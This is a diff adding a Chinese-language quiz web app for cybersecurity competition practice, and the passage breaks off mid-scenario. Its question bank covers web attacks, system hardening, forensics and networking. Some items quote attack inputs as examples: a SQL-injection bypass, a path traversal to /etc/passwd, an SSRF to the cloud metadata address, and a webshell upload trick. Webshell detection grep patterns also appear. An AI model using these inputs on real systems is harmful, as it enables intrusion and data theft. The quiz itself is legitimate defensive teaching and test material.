@@ -1,0 +1,716 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="data:," />
+<title>网络安全备赛刷题</title>
+<style>
+  :root{
+    color-scheme:dark;
+    --bg:#0b0f0c; --surface:#131813; --surface-2:#1a211a;
+    --text:#e6efe7; --dim:#93a894; --border:#263026;
+    --accent:#4ade80; --on-accent:#07130b;
+    --danger:#f87171; --danger-bg:#2a1517; --ok-bg:#12271a;
+    --radius:12px;
+    --term:"JetBrains Mono",ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;
+  }
+  @media (prefers-color-scheme:light){
+    :root{
+      color-scheme:light;
+      --bg:#eef3ee; --surface:#ffffff; --surface-2:#e3ece3;
+      --text:#14211a; --dim:#5c7263; --border:#cfdccf;
+      --accent:#15803d; --on-accent:#ffffff;
+      --danger:#dc2626; --danger-bg:#fdecec; --ok-bg:#e2f5e8;
+    }
+  }
+  *{box-sizing:border-box}
+  html{-webkit-text-size-adjust:100%}
+  body{
+    margin:0;background:var(--bg);color:var(--text);
+    font-family:-apple-system,BlinkMacSystemFont,"PingFang SC","Hiragino Sans GB","Microsoft YaHei","Noto Sans CJK SC",sans-serif;
+    padding-bottom:max(env(safe-area-inset-bottom,0px),var(--bottom-padding,0px));
+  }
+  button{font:inherit;color:inherit;background:none;border:none;cursor:pointer;min-height:2.75rem;padding:0}
+  input{font:inherit}
+  a{color:var(--accent)}
+  .wrap{max-width:42rem;margin:0 auto;padding:0 1rem 2.5rem}
+  .term{font-family:var(--term)}
+  .dim{color:var(--dim)} .accent{color:var(--accent)} .danger{color:var(--danger)}
+  .card{background:var(--surface);border-radius:var(--radius);padding:1rem}
+  .note{background:var(--surface-2);border-radius:var(--radius);padding:.5rem .75rem;font-size:.875rem;line-height:1.65;color:var(--dim)}
+  .note strong{color:var(--text)}
+  .btn{display:block;width:100%;border-radius:var(--radius);padding:.65rem 1rem;font-weight:700;text-align:center}
+  .btn-primary{background:var(--accent);color:var(--on-accent)}
+  .btn-outline{border:1px solid var(--accent);color:var(--accent);background:var(--surface)}
+  .btn-plain{border:1px solid var(--border);background:var(--surface);font-weight:600}
+  .btn-danger{background:var(--danger);color:#fff}
+  .btn-danger-outline{border:1px solid var(--danger);color:var(--danger);background:transparent;font-weight:600}
+  .btn:disabled{opacity:.4;cursor:default}
+  .bar{height:.5rem;border-radius:999px;background:var(--surface-2);overflow:hidden}
+  .bar>i{display:block;height:100%;background:var(--accent);transition:width .25s}
+  .tag{font-family:var(--term);background:var(--surface-2);border-radius:.375rem;padding:.25rem .5rem;font-size:.75rem;color:var(--dim)}
+  .tag-hot{color:var(--accent);font-weight:700}
+  .topbar{display:flex;align-items:center;justify-content:space-between;gap:.5rem;padding-top:1rem}
+  .topbar .back{padding:0 .5rem;color:var(--dim);font-size:1rem}
+  .topbar h2{font-family:var(--term);font-size:1.125rem;margin:0}
+  .spacer{width:3.5rem;flex-shrink:0}
+  h1.kicker{font-family:var(--term);font-size:.875rem;font-weight:500;letter-spacing:.02em;color:var(--accent);margin:1.5rem 0 0;line-height:1.6}
+  h2.sec{font-family:var(--term);font-size:1.125rem;margin:2rem 0 0}
+  .stats{display:grid;grid-template-columns:repeat(3,1fr);gap:.75rem;margin-top:1rem}
+  .stat{background:var(--surface);border-radius:var(--radius);padding:.75rem;text-align:left;width:100%}
+  .stat b{font-family:var(--term);font-size:1.875rem;line-height:1.2;display:block}
+  .stat span{font-size:.75rem;color:var(--dim);display:block;margin-top:.25rem}
+  .grid2{display:grid;grid-template-columns:1fr 1fr;gap:.75rem;margin-top:.75rem}
+  .stack{display:flex;flex-direction:column;gap:.75rem}
+  .entry{display:block;width:100%;text-align:left;border-radius:var(--radius);padding:.85rem 1rem}
+  .entry b{display:block;font-size:1rem}
+  .entry span{display:block;font-size:.875rem;margin-top:.25rem;line-height:1.6}
+  .entry-solid{background:var(--accent);color:var(--on-accent)}
+  .entry-solid span{opacity:.85}
+  .entry-outline{border:1px solid var(--accent);background:var(--surface)}
+  .entry-outline b{color:var(--accent)}
+  .entry-outline span{color:var(--dim)}
+  .opt{display:flex;align-items:flex-start;gap:.75rem;width:100%;text-align:left;border:2px solid var(--border);background:var(--surface);
+       border-radius:var(--radius);padding:.8rem 1rem;font-size:1rem;line-height:1.65;min-height:3.25rem}
+  .opt .letter{font-family:var(--term);font-weight:700;flex-shrink:0}
+  .opt .mark{margin-left:auto;font-weight:700;flex-shrink:0}
+  .opt.sel{border-color:var(--accent);background:var(--surface-2)}
+  .opt.right{border-color:var(--accent);background:var(--ok-bg)}
+  .opt.wrong{border-color:var(--danger);background:var(--danger-bg)}
+  .opt.faded{opacity:.7}
+  .stem{font-size:1.125rem;font-weight:600;line-height:1.7;margin:1rem 0 0}
+  .scene{background:var(--surface-2);border-radius:var(--radius);padding:1rem;margin-top:1rem}
+  .scene p{margin:.5rem 0 0;line-height:1.7}
+  .verdict{font-family:var(--term);font-size:1.125rem;font-weight:800;margin:1.25rem 0 0}
+  .explain{background:var(--surface);border-radius:var(--radius);padding:1rem;margin-top:.75rem;line-height:1.75}
+  .explain p{margin:0}
+  .explain p+p{margin-top:.6rem}
+  .src{font-family:var(--term);font-size:.75rem;color:var(--dim)}
+  .score{font-family:var(--term);font-size:3rem;font-weight:800;margin:.75rem 0 0}
+  .score small{font-size:1.5rem;color:var(--dim);font-weight:500}
+  .check-item label{display:flex;align-items:flex-start;gap:.75rem;cursor:pointer;padding:.25rem 0}
+  .check-item input[type=checkbox]{width:1.5rem;height:1.5rem;flex-shrink:0;margin:.15rem 0 0;accent-color:var(--accent)}
+  .check-item .t{font-weight:700;line-height:1.65}
+  .check-item.done .t{color:var(--dim);text-decoration:line-through}
+  .check-item.done{opacity:.85}
+  .search{width:100%;border:1px solid var(--border);background:var(--surface);color:var(--text);
+          border-radius:var(--radius);padding:.8rem 1rem;font-size:1rem;margin-top:.5rem;min-height:3rem}
+  .search::placeholder{color:var(--dim)}
+  .cmd{display:flex;align-items:flex-start;gap:.5rem;background:var(--surface-2);border-radius:var(--radius);padding:.5rem .75rem}
+  .cmd code{font-family:var(--term);font-size:.875rem;line-height:1.65;word-break:break-all;flex:1;min-width:0;padding:.35rem 0}
+  .cmd button{font-family:var(--term);font-size:.875rem;font-weight:700;color:var(--accent);padding:0 .5rem;flex-shrink:0}
+  .group-head{display:flex;align-items:center;justify-content:space-between;gap:.75rem;width:100%;text-align:left;
+              background:var(--surface);border-radius:var(--radius);padding:.85rem 1rem}
+  .linkish{color:var(--dim);text-decoration:underline;text-underline-offset:4px;font-size:.875rem;padding:.5rem 0;text-align:left}
+  .notice{margin-top:.75rem;background:var(--surface-2);border-radius:var(--radius);padding:.5rem .75rem;font-size:.875rem;color:var(--dim);line-height:1.6}
+  .row-between{display:flex;align-items:baseline;justify-content:space-between;gap:.75rem}
+  .mt1{margin-top:.25rem}.mt2{margin-top:.5rem}.mt3{margin-top:.75rem}.mt4{margin-top:1rem}.mt5{margin-top:1.25rem}.mt6{margin-top:1.5rem}.mt8{margin-top:2rem}
+  .sm{font-size:.875rem}.xs{font-size:.75rem}.lh{line-height:1.7}
+  @media (prefers-reduced-motion:reduce){.bar>i{transition:none}}
+</style>
+</head>
+<body>
+<main class="wrap" id="app"></main>
+<script>
+"use strict";
+var DATA = {"categories":["Web 安全","系统加固","数字取证","网络配置"],"bank":[{"qkey":"web-sqli-1","category":"Web 安全","qtype":"single","stem":"登录接口把用户输入直接拼进 SQL 查询。输入用户名 admin' -- 后成功绕过密码登录，这利用的是哪类漏洞？","options":["跨站脚本（XSS）","SQL 注入","跨站请求伪造（CSRF）","服务器端请求伪造（SSRF）"],"answer":[1],"explanation":"单引号闭合了字符串，-- 把后面的密码校验注释掉，属于典型的 SQL 注入。防御首选参数化查询（预编译），而不是黑名单过滤引号。","source":"世赛《网络安全》Web 安全方向 · SQL 注入基础"},{"qkey":"web-sqli-2","category":"Web 安全","qtype":"single","stem":"对存在注入点的参数做 UNION 注入时，要让联合查询结果正常回显，必须先确定什么？","options":["数据库的版本号","原查询的字段（列）数","服务器的操作系统","目标网站的管理员邮箱"],"answer":[1],"explanation":"UNION SELECT 要求前后两个查询列数一致、对应列类型兼容，所以先用 ORDER BY 或逐个加 NULL 试出列数，是联合注入的第一步。","source":"世赛《网络安全》Web 安全方向 · SQL 注入进阶"},{"qkey":"web-xss-1","category":"Web 安全","qtype":"single","stem":"留言板提交的脚本内容被存进数据库，其他用户打开页面时脚本自动执行。这属于哪种 XSS？","options":["反射型 XSS","DOM 型 XSS","存储型 XSS","盲打 XSS"],"answer":[2],"explanation":"恶意脚本被持久化存储在服务端、随页面分发给其他访客，是存储型 XSS，危害面最大。防御要做输出编码 + 输入校验，有条件再上 CSP。","source":"世赛《网络安全》Web 安全方向 · XSS"},{"qkey":"web-upload-1","category":"Web 安全","qtype":"single","stem":"头像上传功能只校验了文件扩展名。下列哪种做法最可能绕过它上传 WebShell？","options":["把图片压缩后再上传","改文件名为 shell.php 并配合服务器解析漏洞或双扩展名","把图片改成正方形","用手机而不是电脑上传"],"answer":[1],"explanation":"只靠扩展名校验挡不住改后缀、双扩展名（shell.php.jpg 在某些解析配置下）、解析漏洞等绕过。正规防御是白名单扩展名 + 重命名 + 上传目录禁止脚本执行，多层一起上。","source":"世赛《网络安全》Web 安全方向 · 文件上传"},{"qkey":"web-csrf-1","category":"Web 安全","qtype":"single","stem":"下列哪项是防御 CSRF 最常用的有效手段？","options":["把表单改成 POST 提交","在表单中加入不可预测的 CSRF Token 并在服务端校验","把 Cookie 设置为 HttpOnly","隐藏表单的提交按钮"],"answer":[1],"explanation":"CSRF 利用的是浏览器自动携带 Cookie，攻击者读不到随机 Token 就无法伪造合法请求。HttpOnly 防的是 XSS 窃取 Cookie，和 CSRF 不是一回事；只改 POST 也挡不住伪造的 POST 请求。","source":"世赛《网络安全》Web 安全方向 · CSRF"},{"qkey":"web-rce-1","category":"Web 安全","qtype":"single","stem":"页面参数 page 的值被直接传给 include 包含。当 page=../../../../etc/passwd 时读到了系统文件，这利用的是？","options":["文件包含 / 目录穿越","反序列化漏洞","越权访问","弱口令"],"answer":[0],"explanation":"../ 是目录穿越，配合本地文件包含（LFI）可以读任意文件甚至包含日志、session 文件 getshell。防御：包含文件名白名单、禁止用户控制路径。","source":"世赛《网络安全》Web 安全方向 · 文件包含"},{"qkey":"web-auth-1","category":"Web 安全","qtype":"single","stem":"用户改自己资料时把请求里的 id=1001 改成 id=1002，成功看到了别人的资料。这属于哪类问题？","options":["水平越权（IDOR）","垂直越权","SQL 注入","会话固定"],"answer":[0],"explanation":"同级别用户之间越权访问他人数据是水平越权，根源是服务端没校验「这个资源是不是属于当前登录用户」。光隐藏前端入口没用，必须服务端逐请求鉴权。","source":"世赛《网络安全》Web 安全方向 · 权限控制"},{"qkey":"web-judge-1","category":"Web 安全","qtype":"judge","stem":"判断：把密码用 MD5 加密后存数据库，就能很好地抵御撞库和彩虹表攻击。","options":["正确","错误"],"answer":[1],"explanation":"MD5 速度快、无盐，彩虹表和 GPU 爆破都很便宜。存密码应该用 bcrypt / Argon2 这类带盐的慢哈希算法。","source":"世赛《网络安全》Web 安全方向 · 口令存储"},{"qkey":"web-multi-1","category":"Web 安全","qtype":"multi","stem":"下列哪些属于服务端对 SQL 注入的有效防御措施？（多选）","options":["使用参数化查询 / 预编译语句","对输入做最小权限的数据库账号隔离","把报错信息详细返回给前端方便调试","使用 ORM 框架并避免手写拼接 SQL"],"answer":[0,1,3],"explanation":"参数化查询是根本解；最小权限账号能降低注入成功后的破坏面；ORM 默认走参数化。把详细报错回显给前端反而会给报错注入递情报，是反面做法。","source":"世赛《网络安全》Web 安全方向 · SQL 注入防御"},{"qkey":"web-ssrf-1","category":"Web 安全","qtype":"single","stem":"网站有「输入网址生成截图」功能，攻击者填入内网地址 http://169.254.169.254/ 拿到了云主机元数据。这类漏洞叫？","options":["SSRF（服务器端请求伪造）","XXE","点击劫持","DNS 重绑定以外的浏览器漏洞"],"answer":[0],"explanation":"让服务器替自己去访问内网或云元数据接口就是 SSRF。防御要校验目标地址、禁止内网网段、禁用跳转跟随，并给元数据接口加认证。","source":"世赛《网络安全》Web 安全方向 · SSRF"},{"qkey":"hard-ssh-1","category":"系统加固","qtype":"single","stem":"Linux 服务器加固 SSH，下列哪项配置能禁止 root 直接远程登录？","options":["sshd_config 中设置 PermitRootLogin no","把 SSH 端口改成 22 以外的端口","删除 /etc/passwd 中的 root 行","给 root 设置一个复杂密码"],"answer":[0],"explanation":"PermitRootLogin no 是正解：用普通账号登录再 sudo 提权。改端口只能减少扫描噪音，不算真正的访问控制；删 passwd 里的 root 会把系统搞坏。","source":"世赛《网络安全》系统加固方向 · Linux 服务加固"},{"qkey":"hard-perm-1","category":"系统加固","qtype":"single","stem":"Linux 文件权限显示为 -rwxr-x---，换算成数字表示是？","options":["750","755","640","700"],"answer":[0],"explanation":"属主 rwx=7，属组 r-x=5，其他人 ---=0，所以是 750。比赛里 chmod 数字法是必考基本功，别在这种题上丢分。","source":"世赛《网络安全》系统加固方向 · Linux 权限"},{"qkey":"hard-shadow-1","category":"系统加固","qtype":"single","stem":"在 Linux 中，真正存放用户密码哈希的文件是？","options":["/etc/passwd","/etc/shadow","/etc/group","/etc/hosts"],"answer":[1],"explanation":"/etc/passwd 只存账号基本信息，密码字段是占位符 x；哈希在 /etc/shadow，且只有 root 可读——这本身就是一道加固检查项。","source":"世赛《网络安全》系统加固方向 · Linux 账户安全"},{"qkey":"hard-win-1","category":"系统加固","qtype":"single","stem":"Windows 服务器加固时，要求「密码必须符合复杂性要求、最小长度 8 位」，应该在哪里配置？","options":["控制面板的用户账户页面","本地安全策略 → 账户策略 → 密码策略","任务管理器的启动选项卡","设备管理器的驱动设置"],"answer":[1],"explanation":"密码策略、账户锁定策略都在本地安全策略（secpol.msc）的账户策略里，域环境则用组策略统一下发。这是 Windows 加固模块的固定考点。","source":"世赛《网络安全》系统加固方向 · Windows 安全策略"},{"qkey":"hard-sudo-1","category":"系统加固","qtype":"single","stem":"要给运维同事开 sudo 权限又不给完整 root，下列哪种做法最规范？","options":["把他的账号密码和 root 设成一样","在 /etc/sudoers 中用 visudo 只授权他能执行的指定命令","把他的 UID 改成 0","让他日常直接用 root 登录"],"answer":[1],"explanation":"最小权限原则：sudoers 里按命令授权，并用 visudo 编辑（它会做语法校验，直接改错会把 sudo 锁死）。UID 改 0 等于又造了一个 root，是大忌。","source":"世赛《网络安全》系统加固方向 · 权限最小化"},{"qkey":"hard-service-1","category":"系统加固","qtype":"multi","stem":"一台对外提供 Web 服务的 Linux 服务器，下列哪些属于合理的加固动作？（多选）","options":["关闭不需要的服务和端口（如 Telnet、FTP 明文服务）","开启防火墙并只放行 80/443 和管理端口","为了方便维护，开启 root 的 SSH 密码登录","定期更新系统和应用的安全补丁"],"answer":[0,1,3],"explanation":"减少攻击面（关服务、防火墙白名单）+ 及时打补丁是加固主线。开 root 密码登录是往回走，爆破风险直接拉满。","source":"世赛《网络安全》系统加固方向 · 服务与补丁管理"},{"qkey":"hard-judge-1","category":"系统加固","qtype":"judge","stem":"判断：只要把 SSH 端口从 22 改成其他端口，就不需要再设置口令策略和登录限制了。","options":["正确","错误"],"answer":[1],"explanation":"改端口只是减少自动扫描的噪音，端口扫描一下就露馅。强口令、密钥登录、失败锁定、禁止 root 登录一个都不能少。","source":"世赛《网络安全》系统加固方向 · 加固误区"},{"qkey":"hard-log-1","category":"系统加固","qtype":"single","stem":"Linux 中记录 SSH 登录成功与失败的安全日志，默认位于？","options":["/var/log/secure（RHEL 系）或 /var/log/auth.log（Debian 系）","/var/log/maillog","/tmp/login.log","/etc/login.defs"],"answer":[0],"explanation":"认证相关日志在 secure / auth.log 里，爆破排查就看它。加固时还要确认 rsyslog 正常运行、日志有轮转和留存，别等出事才发现没日志。","source":"世赛《网络安全》系统加固方向 · 日志管理"},{"qkey":"for-disk-1","category":"数字取证","qtype":"single","stem":"对涉案硬盘做取证，第一步的规范操作是？","options":["直接开机进系统找文件","通过写保护设备做逐扇区镜像，再对镜像分析","先把可疑文件复制到 U 盘","运行一次磁盘清理再分析"],"answer":[1],"explanation":"取证铁律：不直接操作原始证据。写保护 + 镜像 + 校验哈希，原始盘封存，后面所有分析都在镜像上做，这样证据链才站得住。","source":"世赛《网络安全》数字取证方向 · 证据保全"},{"qkey":"for-hash-1","category":"数字取证","qtype":"single","stem":"镜像完成后计算哈希值（如 SHA-256）的主要目的是？","options":["压缩镜像体积","验证镜像与原始介质内容一致、未被篡改","给镜像加密","提高后续读取速度"],"answer":[1],"explanation":"哈希是证据完整性的指纹：取证前后各算一次，一致才能证明分析对象和原始证据是同一份。注意 MD5/SHA-1 已不推荐，优先 SHA-256。","source":"世赛《网络安全》数字取证方向 · 完整性校验"},{"qkey":"for-mem-1","category":"数字取证","qtype":"single","stem":"对一台还在运行的涉案主机取证，为什么强调先采集内存再断电？","options":["内存读取速度更快","内存是易失性数据，断电后进程、连接、解密密钥等信息会丢失","内存里的文件比硬盘多","断电会损坏硬盘"],"answer":[1],"explanation":"易失性顺序（order of volatility）是取证基本功：寄存器/缓存 → 内存 → 网络连接 → 磁盘。先抢内存，才能拿到运行中进程、网络会话和内存里的密钥。","source":"世赛《网络安全》数字取证方向 · 易失性数据采集"},{"qkey":"for-vol-1","category":"数字取证","qtype":"single","stem":"分析 Windows 内存镜像时，最常用的开源框架是？","options":["Volatility","Wireshark","Nmap","John the Ripper"],"answer":[0],"explanation":"Volatility 是内存取证的标准工具，能列进程、查网络连接、导出进程内存等。Wireshark 是抓包分析，Nmap 是扫描，别张冠李戴。","source":"世赛《网络安全》数字取证方向 · 内存分析工具"},{"qkey":"for-del-1","category":"数字取证","qtype":"single","stem":"普通删除的文件常常还能被恢复，根本原因是？","options":["删除只是移除文件系统中的索引/标记，数据区内容在被覆盖前仍然存在","操作系统会把删除的文件自动备份到云端","硬盘有隐藏的回收站分区保存所有文件","文件其实被压缩了而不是删除"],"answer":[0],"explanation":"删除一般只改目录项和分配表标记，数据本体还在未分配空间里，直到被新数据覆盖。这也是恢复软件和取证雕刻（carving）能工作的原理；SSD 的 TRIM 则会让恢复难得多。","source":"世赛《网络安全》数字取证方向 · 删除文件恢复"},{"qkey":"for-log-1","category":"数字取证","qtype":"single","stem":"Windows 事件日志中，事件 ID 4625 表示什么？","options":["账户登录成功","账户登录失败","新建了一个用户账户","系统关机"],"answer":[1],"explanation":"4624 是登录成功，4625 是登录失败，4720 是新建账户。排查爆破就看短时间内大量 4625，这几个 ID 建议直接背下来。","source":"世赛《网络安全》数字取证方向 · Windows 事件日志"},{"qkey":"for-judge-1","category":"数字取证","qtype":"judge","stem":"判断：为了分析方便，可以直接在原始证据硬盘上安装取证软件并运行。","options":["正确","错误"],"answer":[1],"explanation":"在原始介质上写任何东西都会改变证据（时间戳、未分配空间都可能变），直接破坏证据链。必须写保护做镜像，在镜像副本上分析。","source":"世赛《网络安全》数字取证方向 · 取证规范"},{"qkey":"for-multi-1","category":"数字取证","qtype":"multi","stem":"应急响应时判断一台主机是否被入侵，下列哪些是应该优先检查的痕迹？（多选）","options":["异常的用户账户和计划任务 / 启动项","对外连接的异常网络会话和进程","显示器壁纸是否被更换","系统与安全日志中的异常登录记录"],"answer":[0,1,3],"explanation":"账户、持久化（计划任务/启动项）、网络连接、登录日志是入侵痕迹的四件套。壁纸跟入侵判断没关系，别被干扰项带跑。","source":"世赛《网络安全》数字取证方向 · 入侵痕迹排查"},{"qkey":"net-subnet-1","category":"网络配置","qtype":"single","stem":"一个 /26 子网（掩码 255.255.255.192）里，可用主机地址有多少个？","options":["62","64","30","126"],"answer":[0],"explanation":"/26 主机位 6 位，共 64 个地址，减去网络地址和广播地址，可用 62 个。这类计算比赛里出现频率极高，要能口算。","source":"世赛《网络安全》网络配置方向 · 子网划分"},{"qkey":"net-vlan-1","category":"网络配置","qtype":"single","stem":"交换机端口配置为 access 模式和 trunk 模式，核心区别是？","options":["access 口只能接一台终端且不带 VLAN 标签，trunk 口可承载多个 VLAN 并打标签","access 口速率更快","trunk 口只能用于连接打印机","两者没有区别，只是叫法不同"],"answer":[0],"explanation":"Access 口属于单个 VLAN、帧不带标签，一般接终端；Trunk 口用 802.1Q 标签承载多个 VLAN，一般用于交换机互联或接支持 VLAN 的设备。世赛网络模块常考。","source":"世赛《网络安全》网络配置方向 · VLAN"},{"qkey":"net-dhcp-1","category":"网络配置","qtype":"single","stem":"DHCP 客户端获取地址的四步交互（DORA）顺序是？","options":["Discover → Offer → Request → ACK","Offer → Discover → ACK → Request","Request → Discover → Offer → ACK","Discover → Request → Offer → ACK"],"answer":[0],"explanation":"发现、提供、请求、确认，首字母 DORA。抓包题里看到广播 Discover 和服务器 Offer 就要能对上号。","source":"世赛《网络安全》网络配置方向 · DHCP"},{"qkey":"net-acl-1","category":"网络配置","qtype":"single","stem":"在路由器 ACL 中，标准 ACL 和扩展 ACL 的主要区别是？","options":["标准 ACL 只能按源 IP 过滤，扩展 ACL 可按源/目的 IP、协议和端口过滤","标准 ACL 只能用在交换机上","扩展 ACL 不能拒绝流量","两者过滤能力完全相同"],"answer":[0],"explanation":"标准 ACL 看源地址，粒度粗，一般靠近目的端放；扩展 ACL 能细到端口和协议，一般靠近源端放。放置位置也是常考的坑。","source":"世赛《网络安全》网络配置方向 · ACL"},{"qkey":"net-route-1","category":"网络配置","qtype":"single","stem":"主机 A 和主机 B 不在同一网段，A 要访问 B，数据包首先会被发到哪里？","options":["B 的 MAC 地址","A 的默认网关","DNS 服务器","广播给全网所有主机"],"answer":[1],"explanation":"跨网段通信先交给默认网关（三层设备）转发，ARP 解析的也是网关的 MAC。判断「同网段直达、跨网段找网关」是排障的第一分岔口。","source":"世赛《网络安全》网络配置方向 · 路由基础"},{"qkey":"net-port-1","category":"网络配置","qtype":"multi","stem":"下列端口与服务的对应关系，正确的有哪些？（多选）","options":["22 — SSH","3389 — 远程桌面（RDP）","445 — SMB","23 — HTTPS"],"answer":[0,1,2],"explanation":"23 是 Telnet（明文，老古董，加固时要关），HTTPS 是 443。常见端口号是硬基本功：21 FTP、22 SSH、53 DNS、80 HTTP、443 HTTPS、445 SMB、3389 RDP。","source":"世赛《网络安全》网络配置方向 · 常见端口"},{"qkey":"net-judge-1","category":"网络配置","qtype":"judge","stem":"判断：把内网服务器的 80 端口通过 NAT 映射到公网后，内网其他主机就无法再访问这台服务器了。","options":["正确","错误"],"answer":[1],"explanation":"端口映射（DNAT）只影响从公网进来的访问路径，内网主机仍可用内网地址正常访问。NAT 转换和内网互通是两回事。","source":"世赛《网络安全》网络配置方向 · NAT"},{"qkey":"net-ospf-1","category":"网络配置","qtype":"single","stem":"OSPF 协议属于哪一类路由协议？","options":["距离矢量协议","链路状态协议","路径矢量协议","静态路由协议"],"answer":[1],"explanation":"OSPF 是链路状态协议，每台路由器维护全网拓扑数据库并用 SPF 算法算最短路径；RIP 才是距离矢量，BGP 是路径矢量。","source":"世赛《网络安全》网络配置方向 · 动态路由"}],"scenarios":[{"qkey":"sc-ir-order","topic":"应急响应流程顺序","qtype":"single","scene":"凌晨 2 点，监控告警：生产 Web 服务器 CPU 跑满，对外网一个陌生 IP 持续发包，疑似已被入侵。你是当班应急人员，刚登录上这台机器。","stem":"下面哪组操作顺序是正确的应急响应开局？","options":["先删掉可疑文件和进程，再慢慢看日志找原因","先拔网线/隔离主机 → 保全证据（内存、进程、连接、日志）→ 再排查清除 → 最后修复与恢复","先重启服务器让异常进程消失，再补看日志","先全盘杀毒扫描，扫完再决定要不要隔离"],"answer":[1],"explanation":"应急响应的铁律是先止血、再留证、后清除：隔离切断攻击者通道和外连，保全易失证据（内存、网络连接、进程列表重启或清除后就没了），然后才谈排查、清除和恢复业务。","keyPoints":"顺序背下来：隔离 → 取证保全 → 排查分析 → 清除根除 → 修复加固 → 恢复上线 → 复盘。易失性顺序：内存/连接 > 磁盘文件 > 日志。","trap":"易错点：上来就删文件、杀进程、重启——证据全毁，还可能惊动攻击者销毁痕迹；先杀毒扫描同理，扫描会改动大量文件时间戳。","source":"参考题型：事件响应流程（太原 2025 模块 A / 新疆 2024 事件响应模块）"},{"qkey":"sc-webshell","topic":"webshell 排查","qtype":"multi","scene":"一台 Linux 服务器上的 PHP 站点被安全设备告警「疑似 webshell 外连」。你 SSH 登录后，要定位 webshell 文件并确认它是怎么进来的。","stem":"下列哪些排查动作是对的？（多选）","options":["在 Web 目录按修改时间找近期新增/被改的脚本：find /var/www -name '*.php' -mtime -7","查 Web 访问日志中对可疑文件的 POST 记录和上传接口的访问记录，定位上传时间点与来源 IP","用 grep 在 Web 目录里搜 eval、assert、base64_decode、$_POST 等高危函数组合","找到可疑文件后立刻删除，再回头查日志确认入口"],"answer":[0,1,2],"explanation":"webshell 排查三件套：按时间找新文件（find -mtime）、按特征找马（grep 高危函数）、顺日志找入口（上传点、POST 记录、来源 IP）。三者交叉印证才能确认入口漏洞，光删文件不堵入口等于白删。","keyPoints":"find /var/www -type f -name '*.php' -mtime -7；grep -rn 'eval\\|assert\\|base64_decode' /var/www；日志看 access_log 里对该文件的请求与 upload 接口记录。","trap":"易错点：D 是大忌——先删文件再查日志，入口和攻击时间线就断了。正确做法是先备份留证（cp 出来算哈希）再清除。","source":"参考题型：Web 应急响应 / webshell 查杀（全国职业院校真题应急响应阶段同类题型）"},{"qkey":"sc-proc-port","topic":"进程/端口/连接排查","qtype":"single","scene":"一台 CentOS 服务器流量异常。你怀疑有恶意进程在对外连接，需要快速定位「哪个进程在连哪个外部地址、监听了哪些端口」。","stem":"最直接的一组排查命令是？","options":["top 看 CPU，df -h 看磁盘，free -m 看内存","ss -tulpn 看监听端口，ss -antp 看全部连接，再用 ps aux / ls -l /proc/\u003cPID>/exe 定位进程文件","ping 外网测连通性，traceroute 看路由","journalctl 只看最近一小时的系统日志"],"answer":[1],"explanation":"进程/端口/连接排查的标准链条：先 ss -tulpn（监听）与 ss -antp（连接）拿到 PID，再 ps aux 看进程详情，用 ls -l /proc/\u003cPID>/exe 找到进程对应的真实文件路径，最后 lsof -i :端口 或 lsof -p \u003cPID> 看它打开了哪些文件。","keyPoints":"背这组：ss -tulpn｜ss -antp｜ps aux｜ls -l /proc/\u003cPID>/exe｜lsof -p \u003cPID>。老系统没 ss 就用 netstat -tulpn / netstat -antp。","trap":"易错点：只看 top 只能知道谁吃 CPU，定位不到外连；另外注意进程名可以伪装，必须以 /proc/\u003cPID>/exe 的真实路径为准。","source":"参考题型：Linux 应急响应基础排查（太原 2025 模块 A 事件响应）"},{"qkey":"sc-log-timeline","topic":"日志分析与时间线","qtype":"single","scene":"复盘一起入侵：你手里有 Web 访问日志、SSH 登录日志（/var/log/secure）和系统日志。管理员说「攻击者应该是先爆破 SSH 进来的」，但 Web 日志里在同一时段出现了大量对 /admin 的扫描。","stem":"还原攻击时间线时，正确的做法是？","options":["只看 secure 日志确认 SSH 爆破成功的那一条就够了","先统一各日志的时区与时间戳，按时间排序合并，再从最早的异常事件开始串：扫描 → 利用 → 登录 → 横向，每一步都落到具体日志行","按日志文件大小排序，最大的那个最重要","只看攻击成功之后的日志，之前的扫描不用管"],"answer":[1],"explanation":"时间线还原的关键是「多源日志按时间对齐」：先确认各日志时区一致（注意 UTC 与本地时间混杂），再把 Web、SSH、系统日志的关键事件按时间戳合并排序，才能分清谁先谁后——扫描可能在爆破之前，结论不能凭口头推测。","keyPoints":"常用命令：grep 'Failed password' /var/log/secure 看爆破；grep 'Accepted' 看成功登录；awk 按 IP 统计访问次数找扫描源；sort 按时间戳合并多份日志。","trap":"易错点：日志时间戳时区不一致就直接比大小，时间线全错位；还有只看成功事件不看失败尝试，会漏掉爆破阶段和真实攻击源 IP。","source":"参考题型：日志分析 / 时间线还原（新疆 2024 事件响应·取证模块）"},{"qkey":"sc-mem-forensics","topic":"内存取证顺序","qtype":"single","scene":"一台 Windows 主机中了勒索病毒，同事已经把内存镜像（.raw）和磁盘镜像都交给你，要求找出恶意进程和它的注入痕迹。","stem":"用 Volatility 做内存取证时，正确的操作顺序是？","options":["直接删内存里的可疑进程，再慢慢分析","先 imageinfo/pslist 确认系统版本与进程列表 → pstree 看父子关系找异常进程 → netscan 看它的外连 → 再用 dlllist/memdump 提取进程内存深挖","先全盘搜 flag 字符串，找不到再看进程","先把镜像挂载成磁盘，按文件目录翻一遍"],"answer":[1],"explanation":"内存取证讲究从整体到局部：先确认镜像的系统 profile，再列进程（pslist/pstree）找父子关系异常的进程（比如 winword 拉起 powershell），然后 netscan 关联它的网络连接，最后才对目标进程做 dlllist、memdump、malfind 等深度提取。","keyPoints":"Volatility 顺序：imageinfo → pslist/pstree → netscan → dlllist → malfind → memdump。异常信号：系统进程路径不对、svchost 的父进程不是 services.exe、进程无签名 DLL。","trap":"易错点：内存镜像是只读分析对象，绝不能「删进程」；另外 profile 选错会导致 pslist 结果全乱，第一步必须先 imageinfo 确认版本。","source":"参考题型：Windows 内存取证（全国职业院校真题内存取证阶段同类题型）"},{"qkey":"sc-pcap","topic":"pcap 流量分析","qtype":"single","scene":"你拿到一段被入侵时段的 pcap 包。已知内网主机 192.168.1.50 已失陷，要在 Wireshark 里快速定位攻击源 IP 和它用的攻击方式。","stem":"最高效的分析路径是？","options":["从第一个包开始一个一个往下翻","先看「统计 → 协议分级 / 会话」找异常流量占比，再用 ip.src==192.168.1.50 或 ip.addr 过滤，追踪 TCP 流看明文请求内容","只导出所有 HTTP 对象挨个打开","只看 DNS 流量，其他协议不用管"],"answer":[1],"explanation":"pcap 